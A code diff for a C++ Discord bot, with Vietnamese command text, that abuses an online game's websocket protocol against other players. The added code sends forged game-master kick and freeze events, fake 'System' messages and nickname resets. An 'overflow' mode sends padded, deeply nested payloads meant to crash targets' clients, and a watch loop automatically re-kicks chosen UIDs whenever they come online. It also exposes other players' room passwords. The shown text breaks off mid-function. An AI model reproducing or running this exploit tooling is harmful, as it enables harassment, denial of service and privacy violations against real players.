@@ -1069,7 +1069,69 @@ std::vector<uint8_t> cpEncrypt(const std::string& raw) {
     return out;
 }
 
-bool cpWsSendFrame(SockType s, const uint8_t* payload, size_t len, uint8_t opcode = 2) {
+std::string cpDecrypt(const std::vector<uint8_t>& enc) {
+    std::string out(enc.size(), '\0');
+    for (size_t i = 0; i < enc.size(); ++i) {
+        uint32_t x = ((uint32_t)enc[i] ^ CONFIG::CP_ENC_KEY[i & 3]) & 0xFF;
+        out[i] = (char)(uint8_t)(((x << 5) + (x >> 3)) & 0xFF);
+    }
+    return out;
+}
+
+bool cpRecvExact(SockType s, uint8_t* dst, size_t n) {
+    size_t got = 0;
+    while (got < n) {
+        int r = (int)recv(s, reinterpret_cast<char*>(dst + got), (int)(n - got), 0);
+        if (r <= 0) return false;
+        got += (size_t)r;
+    }
+    return true;
+}
+
+std::vector<uint8_t> gCpExtra;
+
+bool cpWsSendFrame(SockType s, const uint8_t* payload, size_t len, uint8_t opcode = 2);
+
+bool cpWsRecvFrame(SockType s, std::vector<uint8_t>& outPayload) {
+    auto recvBuf = [&](uint8_t* dst, size_t n) -> bool {
+        size_t got = 0;
+        if (!gCpExtra.empty()) {
+            size_t take = std::min(n, gCpExtra.size());
+            std::memcpy(dst, gCpExtra.data(), take);
+            gCpExtra.erase(gCpExtra.begin(), gCpExtra.begin() + (ptrdiff_t)take);
+            got += take;
+        }
+        return (got == n) || cpRecvExact(s, dst + got, n - got);
+    };
+    while (true) {
+        uint8_t hdr[2]{};
+        if (!recvBuf(hdr, 2)) return false;
+        uint8_t op = hdr[0] & 0x0F;
+        uint64_t len = hdr[1] & 0x7F;
+        if (len == 126) {
+            uint8_t ext[2]{};
+            if (!recvBuf(ext, 2)) return false;
+            len = ((uint64_t)ext[0] << 8) | ext[1];
+        } else if (len == 127) {
+            uint8_t ext[8]{};
+            if (!recvBuf(ext, 8)) return false;
+            len = 0;
+            for (int i = 0; i < 8; ++i) len = (len << 8) | ext[i];
+        }
+        if (len > (16ULL << 20)) return false;
+        uint8_t mask[4]{};
+        bool masked = (hdr[1] & 0x80) != 0;
+        if (masked && !recvBuf(mask, 4)) return false;
+        std::vector<uint8_t> data((size_t)len);
+        if (len > 0 && !recvBuf(data.data(), (size_t)len)) return false;
+        if (masked) for (size_t i = 0; i < data.size(); ++i) data[i] ^= mask[i & 3];
+        if (op == 8) return false;
+        if (op == 9) { cpWsSendFrame(s, data.data(), data.size(), 10); continue; }
+        if (op == 1 || op == 2) { outPayload = std::move(data); return true; }
+    }
+}
+
+bool cpWsSendFrame(SockType s, const uint8_t* payload, size_t len, uint8_t opcode) {
     uint8_t mask[4];
     randomBytes(mask, 4);
     std::vector<uint8_t> frame;
@@ -1156,30 +1218,202 @@ SockType cpEnsureUnlocked(int64_t selfUin) {
         hdr.append(buf, (size_t)r);
         if (hdr.size() > 16384) { closeSock(sock); return BAD_SOCK; }
     }
+    size_t endHdr = hdr.find("\r\n\r\n");
     if (hdr.substr(0, hdr.find("\r\n")).find("101") == std::string::npos) { closeSock(sock); return BAD_SOCK; }
+    gCpExtra.clear();
+    if (endHdr + 4 < hdr.size()) gCpExtra.assign(hdr.begin() + (ptrdiff_t)(endHdr + 4), hdr.end());
     gCpSock = sock;
     gCpLastTs = nowSec();
     return sock;
 }
 
-bool cpRoutemore(const std::string& evName, int64_t targetUin, const std::vector<json>& params, int64_t selfUin) {
+int gCpSeq = 100;
+
+std::pair<int, json> cpRpc(const std::string& method, const json& args, int64_t selfUin, bool oneway, double timeoutSec) {
     std::lock_guard<std::mutex> lk(gCpMtx);
     for (int attempt = 0; attempt < 2; ++attempt) {
         SockType sock = cpEnsureUnlocked(selfUin);
         if (sock == BAD_SOCK) continue;
-        json args = json::array({evName, std::to_string(targetUin)});
-        for (const auto& p : params) args.push_back(p);
+        setSockTimeout(sock, (int)std::max(500.0, timeoutSec * 1000.0));
+        gCpSeq = (gCpSeq + 1) % 900000 + 100;
+        int seq = oneway ? 0 : gCpSeq;
         int64_t msec = nowMs() % 100000000LL;
-        json pkt = json::array({0, "buddysvr", "routemore", 0, msec, args, json::object()});
+        json pkt = json::array({0, "buddysvr", method, seq, msec, args.is_array() ? args : json::array(), json::object()});
         auto enc = cpEncrypt(pkt.dump(-1, ' ', false, json::error_handler_t::replace));
-        if (!cpWsSendFrame(sock, enc.data(), enc.size(), 2)) {
-            cpCloseUnlocked();
-            continue;
-        }
+        if (!cpWsSendFrame(sock, enc.data(), enc.size(), 2)) { cpCloseUnlocked(); continue; }
         gCpLastTs = nowSec();
-        return true;
+        if (oneway) return {0, json()};
+        double deadline = nowSec() + timeoutSec;
+        bool failed = false;
+        while (nowSec() < deadline) {
+            std::vector<uint8_t> frame;
+            if (!cpWsRecvFrame(sock, frame)) { failed = true; break; }
+            json msg;
+            try { msg = json::parse(cpDecrypt(frame)); } catch (...) { continue; }
+            if (!msg.is_array() || msg.empty()) continue;
+            if (msg[0].is_number_integer() && msg[0].get<int>() == 11 && msg.size() >= 4) {
+                auto ackEnc = cpEncrypt(json::array({11, msg[3]}).dump());
+                cpWsSendFrame(sock, ackEnc.data(), ackEnc.size(), 2);
+                continue;
+            }
+            if (msg[0].is_number_integer() && msg[0].get<int>() == 1) {
+                if (msg.size() >= 6 && msg[5].is_array() && msg[3].is_number_integer() && msg[3].get<int>() == seq) {
+                    int rCode = (!msg[5].empty() && msg[5][0].is_number_integer()) ? msg[5][0].get<int>() : -1;
+                    return {rCode, (msg[5].size() >= 2) ? msg[5][1] : json()};
+                }
+                if (msg.size() >= 3 && msg[1].is_number_integer() && msg[1].get<int>() == seq) {
+                    int rCode = msg[2].is_number_integer() ? msg[2].get<int>() : -1;
+                    return {rCode, (msg.size() >= 4) ? msg[3] : json()};
+                }
+            }
+        }
+        if (failed) cpCloseUnlocked();
     }
-    return false;
+    return {-1, json()};
+}
+
+json cpQueryFriendInfo(int64_t targetUin, int64_t selfUin = 0) {
+    auto [code, info] = cpRpc("friend_info", json::array({targetUin, true}), selfUin, false, 4.0);
+    return (code == 0 && info.is_object()) ? info : json();
+}
+
+json parseLuaStatusinfo(const json& statusinfo) {
+    json res = {{"state", "offline"}, {"room_id", ""}, {"room_password", ""}, {"room_name", ""}, {"map_id", ""}, {"cur_p", nullptr}, {"max_p", nullptr}};
+    if (!statusinfo.is_array() || statusinfo.empty()) return res;
+    if (!statusinfo[0].is_null()) res["state"] = statusinfo[0].is_string() ? statusinfo[0].get<std::string>() : statusinfo[0].dump();
+    if (statusinfo.size() >= 2 && !statusinfo[1].is_null()) {
+        res["room_id"] = statusinfo[1].is_string() ? statusinfo[1].get<std::string>()
+                       : (statusinfo[1].is_number_integer() ? std::to_string(statusinfo[1].get<int64_t>()) : "");
+    }
+    std::string sblob = (statusinfo.size() >= 3 && statusinfo[2].is_string()) ? statusinfo[2].get<std::string>() : "";
+    if (!sblob.empty()) {
+        auto extractStr = [&](const char* key) -> std::string {
+            std::string pat = std::string("[\"") + key + "\"]=\"";
+            size_t p = sblob.find(pat);
+            if (p == std::string::npos) return "";
+            p += pat.size();
+            size_t e = sblob.find('"', p);
+            return (e != std::string::npos) ? sblob.substr(p, e - p) : "";
+        };
+        auto extractInt = [&](const char* key, int& outVal) -> bool {
+            std::string pat = std::string("[\"") + key + "\"]=";
+            size_t p = sblob.find(pat);
+            if (p == std::string::npos) return false;
+            p += pat.size();
+            size_t e = p;
+            while (e < sblob.size() && sblob[e] >= '0' && sblob[e] <= '9') ++e;
+            if (e == p) return false;
+            outVal = std::stoi(sblob.substr(p, e - p));
+            return true;
+        };
+        std::string rn = extractStr("roomname"); if (!rn.empty()) res["room_name"] = rn;
+        std::string pw = extractStr("hostPassword"); if (!pw.empty()) res["room_password"] = pw;
+        std::string mid = extractStr("mapId"); if (mid.empty()) mid = extractStr("worldId");
+        if (!mid.empty()) res["map_id"] = mid;
+        int cp = 0; if (extractInt("curPlayerNum", cp) || extractInt("curPlayer", cp)) res["cur_p"] = cp;
+        int mp = 0; if (extractInt("maxPlayerNum", mp)) res["max_p"] = mp;
+    }
+    return res;
+}
+
+bool cpRoutemore(const std::string& evName, int64_t targetUin, const std::vector<json>& params, int64_t selfUin = 0) {
+    json args = json::array({evName, std::to_string(targetUin)});
+    for (const auto& p : params) args.push_back(p);
+    auto [code, _] = cpRpc("routemore", args, selfUin, true, 3.0);
+    return code == 0;
+}
+
+std::pair<bool, std::string> cpSendDirect(
+    int64_t targetUin,
+    const std::string& modeStr,
+    const std::string& msgText = "",
+    int count = 1,
+    int payloadLen = 1024,
+    const std::string& vectorMode = "all",
+    int64_t selfUin = 0
+) {
+    if (targetUin <= 1000 || isOwnedUin(std::to_string(targetUin))) {
+        return {false, "skip_own_or_invalid"};
+    }
+    int64_t myUin = (selfUin > 1000) ? selfUin : CONFIG::DEFAULT_MAIN_UIN;
+    bool ok = false;
+    std::string m = toLowerAscii(modeStr);
+    if (m == "kick") {
+        ok = cpRoutemore("gm.kick", targetUin, {json{{"FreezeEndTime", 999999999}}}, myUin) || ok;
+        ok = cpRoutemore("gm.kick", targetUin, {0}, myUin) || ok;
+        ok = cpRoutemore("gm.kick", targetUin, {54188}, myUin) || ok;
+        return {ok, "gm.kick"};
+    }
+    if (m == "capture") {
+        int rounds = std::max(1, std::min(count, 25));
+        for (int i = 0; i < rounds; ++i) {
+            ok = cpRoutemore("data.capture", targetUin, {54188}, myUin) || ok;
+            ok = cpRoutemore("gm.kick", targetUin, {0}, myUin) || ok;
+        }
+        return {ok, "data.capture+gm.kick(" + std::to_string(rounds) + "x)"};
+    }
+    if (m == "tips") {
+        ok = cpRoutemore("teamservice.notifyMember", targetUin, {
+            json{{"Type", "NotifyTips"}, {"Text", msgText}, {"ExceptIds", 1000}}
+        }, myUin) || ok;
+        ok = cpRoutemore("speek", targetUin, {
+            msgText, myUin,
+            json{{"Uin", myUin}, {"RoleInfo", json{{"NickName", msgText}, {"Model", 1}, {"SkinID", 0}}}}
+        }, myUin) || ok;
+        return {ok, "tips"};
+    }
+    if (m == "resetnick") {
+        ok = cpRoutemore("SocialHallDataMgr.organize_team_resp", targetUin, {json{{"code", 1}}}, myUin) || ok;
+        ok = cpRoutemore("speek", targetUin, {
+            msgText, myUin,
+            json{{"Uin", myUin}, {"RoleInfo", json{{"NickName", "System"}, {"Model", 1}, {"SkinID", 0}}}}
+        }, myUin) || ok;
+        ok = cpRoutemore("sys.resetnick.update", targetUin, {json{{"active180", 1}}}, myUin) || ok;
+        return {ok, "resetnick"};
+    }
+    if (m == "overflow" || m == "data_overflow") {
+        int rounds = std::max(1, std::min(count > 0 ? count : 120, 400));
+        int plen = std::max(64, std::min(payloadLen > 0 ? payloadLen : 1024, 4096));
+        std::string vec = toLowerAscii(vectorMode.empty() ? "all" : vectorMode);
+        std::string padBlock((size_t)plen, 'X');
+        std::string pad128 = padBlock.substr(0, std::min<size_t>(128, padBlock.size()));
+        std::string pad256 = padBlock.substr(0, std::min<size_t>(256, padBlock.size()));
+        json nestedNode = json{{"v", padBlock}};
+        int depth = (vec == "all" || vec == "stack") ? 48 : 16;
+        for (int d = 0; d < depth; ++d) nestedNode = json{{"n", nestedNode}, {"p", pad128}};
+        int64_t baseTs = (int64_t)nowSec();
+        for (int i = 1; i <= rounds; ++i) {
+            int64_t whoId = 1000000000LL + i;
+            if (vec == "all" || vec == "heap" || vec == "stack") {
+                json batchItems = json::array();
+                for (int j = 1; j <= 20; ++j) batchItems.push_back(json::array({1000000000LL + j, baseTs + (int64_t)i * 20 + j, padBlock}));
+                ok = cpRoutemore("speek", targetUin, {
+                    padBlock + "_" + std::to_string(i), whoId,
+                    json{{"Uin", whoId}, {"RoleInfo", json{{"NickName", pad256}, {"Model", 1}, {"SkinID", 0}}}, {"ext", nestedNode}}
+                }, myUin) || ok;
+                ok = cpRoutemore("chat_query", targetUin, {batchItems}, myUin) || ok;
+                ok = cpRoutemore("FriendTraceMgr.trace_confirm_resp", targetUin, {
+                    json{{"acptValue", 1}, {"outTime", baseTs + 3600 + i}, {"hostGameTk", nestedNode}}
+                }, myUin) || ok;
+            }
+            if (vec == "all" || vec == "freeze") {
+                ok = cpRoutemore("FriendTraceMgr.trace_confirm_req", targetUin, {json{{"playerName", pad256 + "_" + std::to_string(i)}}}, myUin) || ok;
+                ok = cpRoutemore("SocialHallDataMgr.organize_team_req", targetUin, {json{{"token", pad256 + "_" + std::to_string(i)}}}, myUin) || ok;
+            }
+        }
+        return {ok, "overflow_" + vec + "(" + std::to_string(rounds) + "x)"};
+    }
+    if (m == "routemore_all") {
+        ok = cpRoutemore("friend.reconnencted", targetUin, {json::object()}, myUin) || ok;
+        ok = cpRoutemore("mail.item.notify", targetUin, {}, myUin) || ok;
+        ok = cpRoutemore("mail.update", targetUin, {}, myUin) || ok;
+        ok = cpRoutemore("mapbag.update", targetUin, {0}, myUin) || ok;
+        ok = cpRoutemore("mapstore.update", targetUin, {0}, myUin) || ok;
+        ok = cpRoutemore("recharge.ok", targetUin, {}, myUin) || ok;
+        ok = cpRoutemore("TeamVocieManage.TeamVocieOption", targetUin, {json{{"isBanAllMisc", true}, {"isBanSigMisc", false}, {"status", false}}}, myUin) || ok;
+        return {ok, "routemore_all"};
+    }
+    return {false, "unknown_mode"};
 }
 
 bool kickCrashUin(int64_t targetUin, int64_t selfUin) {
@@ -1637,6 +1871,243 @@ void discordReply(const std::string& token, const std::string& chId, const std::
     discordRest(token, "POST", "/channels/" + chId + "/messages", payload);
 }
 
+std::string replaceAllStr(std::string s, const std::string& from, const std::string& to) {
+    if (from.empty()) return s;
+    size_t pos = 0;
+    while ((pos = s.find(from, pos)) != std::string::npos) {
+        s.replace(pos, from.size(), to);
+        pos += to.size();
+    }
+    return s;
+}
+
+json cloudInviteUid(int64_t desUin, const std::string& spec, const std::string& roomTitleIn, const std::string& password) {
+    std::string wid = "36521411564844";
+    std::string rid;
+    std::string mname = "Hat (Moi)";
+    if (spec.find('_') != std::string::npos) {
+        rid = spec;
+    } else if (!spec.empty()) {
+        auto ml = resolvePresetMaps(spec);
+        if (!ml.empty()) { wid = ml[0].first; mname = ml[0].second; }
+        else if (isAllDigits(spec)) { wid = spec; }
+    }
+    AuthToken auth = ensureAuth(false);
+    if (auth.s2.empty()) return json{{"ok", false}, {"error", "no_auth"}};
+
+    if (rid.empty()) {
+        auto live = listMapRooms(wid);
+        for (const auto& rm : live) {
+            if (isOwnedUin(jstr(rm, "owner_uin"))) {
+                rid = jstr(rm, "room_id");
+                break;
+            }
+        }
+        if (rid.empty()) {
+            json cr = createCloudRoom(wid, 6, password);
+            if (cr.value("ok", false)) rid = jstr(cr, "room_id");
+            else return json{{"ok", false}, {"error", "create_room_failed"}};
+        }
+    }
+
+    std::string rname = trim(roomTitleIn).empty() ? mname : trim(roomTitleIn);
+    std::string pwTableStr = "{[\"pw\"]=\"" + replaceAllStr(password, "\"", "\\\"")
+                           + "\",[\"rid\"]=\"" + replaceAllStr(rid, "\"", "\\\"") + "\"}";
+    int64_t worldIdVal = isAllDigits(wid) ? std::stoll(wid) : 36521411564844LL;
+    json extendObj = {
+        {"RoomType", "Onekey_Rent_Room"},
+        {"InviterName", "MiniBot"},
+        {"RoomName", rname},
+        {"RoomUin", auth.uin},
+        {"RoomId", -2},
+        {"PlayerNum", 1},
+        {"PlayerMaxNum", 6},
+        {"RoomVer", CONFIG::APP_VER},
+        {"Password", pwTableStr},
+        {"Type", "InviteJoinRoomA"},
+        {"WorldID", worldIdVal},
+        {"bolJoinWhenPlaying", 1},
+        {"bolSettlement", 0}
+    };
+    std::string jsonExt = extendObj.dump(-1, ' ', false, json::error_handler_t::replace);
+    std::string encStr = urlEncode(base64Encode(reinterpret_cast<const uint8_t*>(jsonExt.data()), jsonExt.size()));
+    int64_t tsNow = (int64_t)nowSec();
+    bool ok = false;
+    ok = cpRoutemore("friend.msg", desUin, {json{
+        {"cmd", "chat_notify"}, {"src_uin", 1000}, {"des_uin", desUin},
+        {"send_time", tsNow}, {"ts", tsNow}, {"show_type", 1}, {"chat_msg", rname},
+        {"online", true}, {"chat_from", 0}, {"pushchannel", 0}, {"extend_data", encStr}
+    }}, auth.uin) || ok;
+    ok = cpRoutemore("InviteJoinRoom", desUin, {json{
+        {"RoomState", "load_begin"}, {"Msg", rname}, {"PassWorld", pwTableStr}
+    }}, auth.uin) || ok;
+    ok = cpRoutemore("InviteJoinRoom", desUin, {json{
+        {"RoomState", "load_end"}, {"Msg", rname}, {"PassWorld", pwTableStr}
+    }}, auth.uin) || ok;
+    return json{{"ok", ok}, {"room_id", rid}, {"map_id", wid}};
+}
+
+bool acchmRenameWs(int64_t uin, const std::string& token, const std::string& devId, const std::string& newName, int64_t& outCode) {
+    outCode = -1;
+    HttpResp cResp = httpReq("GET", CONFIG::ACCHM_WS_CONN_URL, "", {}, 5000);
+    if (!cResp.ok()) return false;
+    std::string rest = trim(cResp.body);
+    if (rest.rfind("ws://", 0) == 0) rest = rest.substr(5);
+    else if (rest.rfind("http://", 0) == 0) rest = rest.substr(7);
+    size_t slash = rest.find('/');
+    std::string hostPort = (slash == std::string::npos) ? rest : rest.substr(0, slash);
+    std::string path = (slash == std::string::npos) ? "/" : rest.substr(slash);
+    size_t colon = hostPort.find(':');
+    std::string host = (colon == std::string::npos) ? hostPort : hostPort.substr(0, colon);
+    std::string portStr = (colon == std::string::npos) ? "80" : hostPort.substr(colon + 1);
+
+    addrinfo hints{}; hints.ai_family = AF_INET; hints.ai_socktype = SOCK_STREAM;
+    addrinfo* res = nullptr;
+    if (getaddrinfo(host.c_str(), portStr.c_str(), &hints, &res) != 0 || !res) return false;
+    SockType sock = socket(res->ai_family, res->ai_socktype, res->ai_protocol);
+    if (sock == BAD_SOCK) { freeaddrinfo(res); return false; }
+    setSockTimeout(sock, 6000);
+    if (connect(sock, res->ai_addr, (int)res->ai_addrlen) != 0) { freeaddrinfo(res); closeSock(sock); return false; }
+    freeaddrinfo(res);
+
+    uint8_t keyRaw[16]; randomBytes(keyRaw, 16);
+    std::string req = "GET " + path + " HTTP/1.1\r\nHost: " + hostPort + "\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: "
+                    + base64Encode(keyRaw, 16) + "\r\nSec-WebSocket-Version: 13\r\n\r\n";
+    if (!sendAllBytes(sock, req.data(), req.size())) { closeSock(sock); return false; }
+
+    std::string hdr; char buf[2048];
+    while (hdr.find("\r\n\r\n") == std::string::npos) {
+        int r = (int)recv(sock, buf, sizeof(buf), 0);
+        if (r <= 0) { closeSock(sock); return false; }
+        hdr.append(buf, (size_t)r);
+        if (hdr.size() > 16384) { closeSock(sock); return false; }
+    }
+    size_t endHdr = hdr.find("\r\n\r\n");
+    if (hdr.substr(0, hdr.find("\r\n")).find("101") == std::string::npos) { closeSock(sock); return false; }
+    std::vector<uint8_t> extra;
+    if (endHdr + 4 < hdr.size()) extra.assign(hdr.begin() + (ptrdiff_t)(endHdr + 4), hdr.end());
+    auto recvBuf = [&](uint8_t* dst, size_t n) -> bool {
+        size_t got = 0;
+        if (!extra.empty()) {
+            size_t take = std::min(n, extra.size());
+            std::memcpy(dst, extra.data(), take);
+            extra.erase(extra.begin(), extra.begin() + (ptrdiff_t)take);
+            got += take;
+        }
+        return (got == n) || cpRecvExact(sock, dst + got, n - got);
+    };
+    auto recvMsg = [&](std::vector<uint8_t>& outRaw) -> bool {
+        while (true) {
+            uint8_t fhdr[2]{}; if (!recvBuf(fhdr, 2)) return false;
+            uint8_t op = fhdr[0] & 0x0F; uint64_t flen = fhdr[1] & 0x7F;
+            if (flen == 126) { uint8_t ext[2]{}; if (!recvBuf(ext, 2)) return false; flen = ((uint64_t)ext[0] << 8) | ext[1]; }
+            else if (flen == 127) { uint8_t ext[8]{}; if (!recvBuf(ext, 8)) return false; flen = 0; for (int i = 0; i < 8; ++i) flen = (flen << 8) | ext[i]; }
+            uint8_t fmask[4]{}; bool masked = (fhdr[1] & 0x80) != 0;
+            if (masked && !recvBuf(fmask, 4)) return false;
+            if (flen > 1048576) return false;
+            std::vector<uint8_t> data((size_t)flen);
+            if (flen > 0 && !recvBuf(data.data(), (size_t)flen)) return false;
+            if (masked) for (size_t i = 0; i < data.size(); ++i) data[i] ^= fmask[i & 3];
+            if (op == 8) return false;
+            if (op == 9) { cpWsSendFrame(sock, data.data(), data.size(), 10); continue; }
+            if (op == 1 || op == 2) { outRaw = std::move(data); return true; }
+        }
+    };
+
+    std::vector<uint8_t> authMp;
+    authMp.push_back(0x94); mpInt(authMp, 0); mpInt(authMp, 1); mpStr(authMp, token);
+    authMp.push_back(0x89);
+    mpStr(authMp, "appid"); mpInt(authMp, std::stoi(CONFIG::CHANNEL));
+    mpStr(authMp, "uin"); mpInt(authMp, uin);
+    mpStr(authMp, "lang"); mpStr(authMp, CONFIG::LANG);
+    mpStr(authMp, "country"); mpStr(authMp, CONFIG::COUNTRY);
+    mpStr(authMp, "zone"); mpStr(authMp, CONFIG::ZONE);
+    mpStr(authMp, "device_id"); mpStr(authMp, devId);
+    mpStr(authMp, "app_version"); mpStr(authMp, CONFIG::APP_VER_STR);
+    mpStr(authMp, "channel"); mpInt(authMp, std::stoi(CONFIG::CHANNEL));
+    mpStr(authMp, "client_type"); mpStr(authMp, CONFIG::CLIENT_TYPE);
+    auto enc = xxteaEncrypt(authMp);
+    if (!cpWsSendFrame(sock, enc.data(), enc.size(), 2)) { closeSock(sock); return false; }
+
+    std::vector<uint8_t> raw;
+    if (!recvMsg(raw)) { closeSock(sock); return false; }
+
+    std::vector<uint8_t> renMp;
+    renMp.push_back(0x97); mpInt(renMp, 0); mpStr(renMp, "baseinfo"); mpStr(renMp, "rename"); mpInt(renMp, 2); mpInt(renMp, 1001);
+    renMp.push_back(0x94); renMp.push_back(0x96);
+    for (int i = 0; i < 6; ++i) mpInt(renMp, 0);
+    mpStr(renMp, newName); renMp.push_back(0xC2); renMp.push_back(0xC2); renMp.push_back(0x80);
+    auto renc = xxteaEncrypt(renMp);
+    if (!cpWsSendFrame(sock, renc.data(), renc.size(), 2)) { closeSock(sock); return false; }
+
+    for (int t = 0; t < 6; ++t) {
+        if (!recvMsg(raw)) break;
+        auto rdec = xxteaDecrypt(raw);
+        size_t roff = 0;
+        json rmsg = mpRead(rdec.data(), rdec.size(), roff);
+        if (rmsg.is_array() && rmsg.size() >= 3 && rmsg[2].is_string()) {
+            std::string mn = rmsg[2].get<std::string>();
+            if (mn == "rename_success") { outCode = 0; closeSock(sock); return true; }
+            if (mn == "rename_fail") {
+                if (rmsg.size() >= 6 && rmsg[5].is_array() && !rmsg[5].empty() && rmsg[5][0].is_number_integer()) {
+                    outCode = rmsg[5][0].get<int64_t>();
+                }
+                closeSock(sock);
+                return false;
+            }
+        }
+    }
+    closeSock(sock);
+    return false;
+}
+
+struct WatchEntry {
+    int64_t uin = 0;
+    std::string chId;
+    std::string lastState;
+    double lastKickTs = 0.0;
+};
+std::mutex gWatchMtx;
+std::map<int64_t, WatchEntry> gWatchMap;
+
+void runWatchLoop(const std::string& token, std::atomic<bool>& stopFlag) {
+    while (!stopFlag.load()) {
+        sleepMs(5000);
+        if (stopFlag.load()) break;
+        std::vector<WatchEntry> list;
+        {
+            std::lock_guard<std::mutex> lk(gWatchMtx);
+            for (const auto& [_, w] : gWatchMap) list.push_back(w);
+        }
+        if (list.empty()) continue;
+        double now = nowSec();
+        for (const auto& w : list) {
+            if (stopFlag.load()) break;
+            json fi = cpQueryFriendInfo(w.uin);
+            if (!fi.is_object() || fi.empty()) continue;
+            bool online = fi.value("online", false);
+            json rs = parseLuaStatusinfo(fi.contains("statusinfo") ? fi["statusinfo"] : json());
+            std::string rid = jstr(rs, "room_id");
+            if (rid.empty() && fi.contains("roomstatus") && fi["roomstatus"].is_object()) {
+                rid = jstr(fi["roomstatus"], "roomid");
+            }
+            if ((online || !rid.empty()) && (now - w.lastKickTs >= 12.0)) {
+                auto [kOk, _m1] = cpSendDirect(w.uin, "kick");
+                auto [cOk, _m2] = cpSendDirect(w.uin, "capture", "", 2);
+                {
+                    std::lock_guard<std::mutex> lk(gWatchMtx);
+                    if (gWatchMap.count(w.uin)) gWatchMap[w.uin].lastKickTs = now;
+                }
+                if (!w.chId.empty() && !token.empty()) {
+                    discordReply(token, w.chId, "", "[Watch GitHub] Phat hien UID `" + std::to_string(w.uin)
+                                 + "` online" + (rid.empty() ? "" : (" trong phong `" + rid + "`"))
+                                 + " -> da ban `kick+capture` (`" + ((kOk || cOk) ? "OK" : "ERR") + "`).");
+                }
+            }
+        }
+    }
+}
+
 void handleDiscordCommand(const std::string& token, const json& msg) {
     if (msg.contains("author") && msg["author"].is_object() && msg["author"].value("bot", false)) return;
     std::string content = jstr(msg, "content");
@@ -1656,21 +2127,169 @@ void handleDiscordCommand(const std::string& token, const json& msg) {
 
     if (cmd == "help" || cmd == "lenh" || cmd == "commands" || cmd == "h") {
         json embed = {
-            {"title", "[Cloud GitHub] Danh Sach Lenh 24/7"},
+            {"title", "[Cloud GitHub] Danh Sach Lenh 24/7 (Khong Can PC)"},
             {"description", "Tien to `?`, `!` hoac `.` | Preset: `all_4`, `both_main`, `hat_main`, `chat_main`, `chat_old`, `hat_vnew`"},
             {"color", 0x2ECC71},
             {"fields", json::array({
-                {{"name", "Lenh GitHub 24/7"}, {"value",
+                {{"name", "Cloud 24/7"}, {"value",
                     "`?dongkhac [preset]` (`?dckhac`, `?kickcloud`) - Dong/kick phong nguoi khac, giu phong minh\n"
                     "`?dongcloud [preset|all]` (`?tatcloud`, `?dc`) - Tat treo & dong phong (`all` = dong sach)\n"
                     "`?treocloud [so] [preset]` (`?tc`, `?mc`) - Bat/doi so phong treo\n"
-                    "`?cloudstatus` (`?ghstatus`) - Xem JSON trang thai treo\n"
-                    "`?help` (`?lenh`) - Xem bang lenh nay"}, {"inline", false}}
+                    "`?keocloud <UID> [map] [ten]` (`?kc`, `?epcloud`) - Keo UID vao Cloud\n"
+                    "`?cloudstatus` (`?ghstatus`) - Xem trang thai treo"}, {"inline", false}},
+                {{"name", "Tac Dong Game & Theo Doi"}, {"value",
+                    "`?checkuid <UID>` (`?uid`, `?check`) | `?kick <UID>` | `?capture <UID> [so]`\n"
+                    "`?tips <UID> <text>` | `?resetnick <UID> [text]` | `?routemore <UID>`\n"
+                    "`?overflow <UID> [so]` (`?flood`, `?stackcrash`, `?heapcrash`, `?freeze`)\n"
+                    "`?watch <UID>` (`?td`) | `?unwatch <UID>` (`?untd`) | `?watchlist` (`?dstd`)\n"
+                    "`?doitenbot [ten]` (`?renamepool`)"}, {"inline", false}}
             })}
         };
         json payload = {{"embeds", json::array({embed})}};
         if (!msgId.empty()) payload["message_reference"] = {{"message_id", msgId}, {"fail_if_not_exists", false}};
         discordRest(token, "POST", "/channels/" + chId + "/messages", payload);
+        return;
+    }
+
+    std::string rest = (body.size() > parts[0].size()) ? trim(body.substr(parts[0].size())) : "";
+    auto tailAfter = [&](const std::string& firstArg) -> std::string {
+        if (firstArg.empty()) return rest;
+        size_t p = rest.find(firstArg);
+        return (p == std::string::npos) ? "" : trim(rest.substr(p + firstArg.size()));
+    };
+
+    if (cmd == "checkuid" || cmd == "uid" || cmd == "check" || cmd == "hd" || cmd == "hoso") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?checkuid <UID>`"); return; }
+        discordRest(token, "POST", "/channels/" + chId + "/typing", json::object());
+        json fi = cpQueryFriendInfo(std::stoll(uStr));
+        if (!fi.is_object() || fi.empty()) { discordReply(token, chId, msgId, "Khong lay duoc thong tin UID `" + uStr + "`."); return; }
+        std::string nick;
+        if (fi.contains("baseinfo") && fi["baseinfo"].is_object() && fi["baseinfo"].contains("RoleInfo") && fi["baseinfo"]["RoleInfo"].is_object()) {
+            nick = jstr(fi["baseinfo"]["RoleInfo"], "NickName");
+        }
+        bool online = fi.value("online", false);
+        json rs = parseLuaStatusinfo(fi.contains("statusinfo") ? fi["statusinfo"] : json());
+        std::string rid = jstr(rs, "room_id");
+        if (rid.empty() && fi.contains("roomstatus") && fi["roomstatus"].is_object()) rid = jstr(fi["roomstatus"], "roomid");
+        std::string rname = jstr(rs, "room_name");
+        std::string rpwd = jstr(rs, "room_password");
+        std::string out = "**[Cloud GitHub] UID `" + uStr + "`** | Ten: **" + (nick.empty() ? "?" : nick)
+                        + "** | Trang thai: **" + (online ? "ONLINE" : "OFFLINE") + "**";
+        if (!rid.empty()) out += "\nPhong: `" + rid + "`" + (rname.empty() ? "" : (" (" + rname + ")")) + (rpwd.empty() ? "" : (" | Pass: `" + rpwd + "`"));
+        discordReply(token, chId, msgId, out);
+        return;
+    }
+
+    if (cmd == "kick" || cmd == "capture" || cmd == "tips" || cmd == "resetnick"
+        || cmd == "routemore" || cmd == "allroute" || cmd == "combo"
+        || cmd == "overflow" || cmd == "flood" || cmd == "stackcrash" || cmd == "sc"
+        || cmd == "heapcrash" || cmd == "hc" || cmd == "freeze") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?" + cmd + " <UID> ...`"); return; }
+        int64_t uin = std::stoll(uStr);
+        discordRest(token, "POST", "/channels/" + chId + "/typing", json::object());
+        std::string mode = cmd;
+        std::string txt = tailAfter(uStr);
+        int cnt = 1, plen = 1024;
+        std::string vec = "all";
+        if (cmd == "capture") {
+            cnt = isAllDigits(argAt(2)) ? std::stoi(argAt(2)) : 5;
+        } else if (cmd == "routemore" || cmd == "allroute" || cmd == "combo") {
+            mode = "routemore_all";
+        } else if (cmd == "overflow" || cmd == "flood" || cmd == "stackcrash" || cmd == "sc" || cmd == "heapcrash" || cmd == "hc" || cmd == "freeze") {
